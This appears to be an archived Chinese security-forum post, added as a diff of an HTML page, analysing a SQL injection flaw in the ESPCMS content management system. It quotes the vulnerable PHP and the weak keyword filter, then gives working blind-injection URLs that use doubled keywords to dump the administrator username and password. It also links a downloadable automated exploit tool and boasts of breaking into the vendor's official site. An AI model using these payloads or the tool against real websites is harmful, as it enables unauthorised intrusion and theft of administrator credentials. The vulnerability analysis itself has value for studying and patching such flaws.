@@ -1,0 +1,310 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Espcms 通杀 SQL注入漏洞分析附EXP+拿下官网</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Espcms 通杀 SQL注入漏洞分析附EXP+拿下官网</h1>
+
+<div class="meta">
+
+作者：value
+
+<br>
+
+发布时间：2013-03-10 14:08:27
+
+<br>
+
+浏览：8053
+
+&nbsp;&nbsp;
+
+评论：43
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Espcms 通杀 SQL注入漏洞分析附EXP+拿下官网</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-03-10 14:08:27</span>
+<span class="meta_comments"><a href="articles-22270.html#comments">43</a></span>
+                        <span class="meta_author"><a href="members-profile-6106.html" title="value" rel="author" class="article-meta-data"><i class="fa fa-user"></i>value</a></span>
+                        <span class="meta_eyes">8053</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+漏洞：Espcms 通杀 SQL注入漏洞分析附EXP <br>
+<br>
+漏洞作者：Seay <br>
+<br>
+博客：<a href="https://www.t00ls.com/" target="_blank">www.cnseay.com</a> <br>
+<br>
+转载请保留以上内容… <br>
+<br>
+<br>
+官网介绍： <br>
+<br>
+易思ESPCMS企业网站管理系统基于LAMP开发构建的企业网站管理系统，它具有操作简单、功能强大、稳定性好、扩展性及安全性强、二次开发及后期维护方便，可以帮您迅速、轻松地构建起一个强大专业的企业网站。 <br>
+<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+<br>
+收录85W <br>
+<br>
+<br>
+<br>
+漏洞在interface/search.php 文件和interface/3gwap_search.php文件in_taglist()函数都存在，一样的问题，以 <br>
+<br>
+interface/search.php为例说明： <br>
+function in_taglist() {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; parent::start_pagetemplate();<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; include_once admin_ROOT . 'public/class_pagebotton.php';<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $page = $this-&gt;fun-&gt;accept('page', 'G');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $page = isset($page) ? intval($page) : 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $lng = (admin_LNG == 'big5') ? $this-&gt;CON['is_lancode'] : admin_LNG;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $tagkey = urldecode($this-&gt;fun-&gt;accept('tagkey', 'R'));<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $tagkey = $this-&gt;fun-&gt;inputcodetrim($tagkey);<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $db_where = ' WHERE lng=\'' . $lng . '\' AND isclass=1';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if (empty($tagkey)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$linkURL = $_SERVER['HTTP_REFERER'];<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$this-&gt;callmessage($this-&gt;lng['search_err'], $linkURL, $this-&gt;lng['gobackbotton']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if (!empty($tagkey)) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$db_where.=" AND FIND_IN_SET('$tagkey',tags)";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $pagemax = 20;<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $pagesylte = 1;<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $templatesDIR = $this-&gt;get_templatesdir('article');<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $templatefilename = $lng . '/' . $templatesDIR . '/search';<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $db_table = db_prefix . 'document';<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $countnum = $this-&gt;db_numrows($db_table, $db_where);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if ($countnum &gt; 0) {<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$numpage = ceil($countnum / $pagemax);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;$numpage = 1;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; }<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $sql = "SELECT did,lng,pid,mid,aid,tid,sid,fgid,linkdid,isclass,islink,ishtml,ismess,isorder,purview,recommend,tsn,title,longtitle,<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;color,author,source,pic,link,oprice,bprice,click,description,keywords,addtime,template,filename,filepath FROM $db_table $db_where LIMIT 0,$pagemax";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $this-&gt;htmlpage = new PageBotton($sql, $pagemax, $page, $countnum, $numpage, $pagesylte, $this-&gt;CON['file_fileex'], 5, $this-&gt;lng['pagebotton'], $this-&gt;lng['gopageurl'], $this-&gt;CON['is_rewrite']);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $sql = $this-&gt;htmlpage-&gt;PageSQL('pid,did', 'down');<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $rs = $this-&gt;db-&gt;query($sql);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; while ($rsList = $this-&gt;db-&gt;fetch_assoc($rs)) {<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+由于$tagkey变量使用了urldecode，从而可以绕过GPC，最终 <br>
+<br>
+$db_where.=” AND FIND_IN_SET(‘$tagkey’,tags)”; <br>
+<br>
+$tagkey被带入SQL语句。 <br>
+<br>
+<br>
+可以看到下面有 <br>
+<br>
+<br>
+$sql = "SELECT did,lng,pid,mid,aid,tid,sid,fgid,linkdid,isclass,islink,ishtml,ismess,isorder,purview,recommend,tsn,title,longtitle,color,author,source,pic,link,oprice,bprice,click,description,keywords,addtime,template,filename,filepath FROM $db_table $db_where LIMIT 0,$pagemax";<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+也被带入数据库查询，两条语句可以注入，可以看到第二条SQL语句是可以查询出数据的。但是由于espcms默认配置是不显示SQL语句错误的，而第一条SQL语句查询出来的是count(*)，即int， <br>
+<br>
+更蛋疼的是只要第一条查询报错，第二条就不会执行。所以只有用第一条盲注来搞了。 <br>
+<br>
+<br>
+<br>
+<br>
+漏洞测试EXP：http://localhost/espcms/index.php?ac=search&amp;at=taglist&amp;tagkey=a%2527 <br>
+<br>
+<br>
+<br>
+<br>
+<br>
+由于espcms本身有防注入函数，在文件 <br>
+<br>
+public\class_function.php inputcodetrim()函数。 <br>
+<br>
+function inputcodetrim($str) {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; if (empty($str)) return $str;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_replace("&amp;", "&amp;", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_replace("&gt;", "&gt;", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_replace("&lt;", "&lt;", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_replace("&lt;", "&lt;", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("select", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("join", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("union", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("where", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("insert", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("delete", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("update", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("like", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("drop", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("create", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("modify", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("rename", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("count", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("from", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("group by", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("concat", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("alter", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = str_ireplace("cas", "cast", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = preg_replace("/&lt;span[^&gt;]+&gt;/i", "&lt;span&gt;", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = preg_replace("/&lt;p[^&gt;]+&gt;/i", "&lt;p&gt;", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = preg_replace("/&lt;font[^&gt;]+&gt;/i", "&lt;font&gt;", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = preg_replace("/width=(\'|\")?[\d%]+(\'|\")?/i", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = preg_replace("/height=(\'|\")?[\d%]+(\'|\")?/i", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; $str = preg_replace("'&lt;style[^\f]*?(\/style&gt;)'si", "", $str);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; return $str;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;}<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+<br>
+只是把关键字替换为空，例如union可uunionnion绕过本身防注入，还可以无视不拦截单引号的waf。 <br>
+<br>
+<br>
+猜解用户名长度 <br>
+<br>
+http://localhost/espcms/index.php?ac=search&amp;at=taglist&amp;tagkey=cnseay.com%2527,tags) or did&gt;1 and 1=(seselectlect length(username) frfromom espcms_admin_member limit 1) limit 1– by seay <br>
+<br>
+<br>
+<br>
+爆破用户名和密码： <br>
+<br>
+http://localhost/espcms/index.php?ac=search&amp;at=taglist&amp;tagkey=cnseay.com%2527,tags) or did&gt;1 and 97=ascii((seselectlect mid(username,1,1) frfromom espcms_admin_member limit 1)) limit 1– by seay <br>
+<br>
+<br>
+<br>
+<br>
+写了个Exp，下载地址：<a href="https://pan.baidu.com/share/link?shareid=449478&amp;uk=4045637737" target="_blank">http://pan.baidu.com/share/link?shareid=449478&amp;uk=4045637737</a> <br>
+<br>
+使用方法：espcms_exp_by_Seay.exe <a href="https://www.t00ls.com/" target="_blank">www.cnseay.com</a> <br>
+<br>
+即可自动爆出表前缀、用户名、跟密码。<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""><br>
+<br>
+最终上个官网的图： <br>
+<br>
+<br>
+<img src="https://www.t00ls.com/images/logo.jpg" onload="thumbImg(this)" alt=""></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6106.html"><span>value</span></a><span class="posts">7篇文章</span><span class="posts">24篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
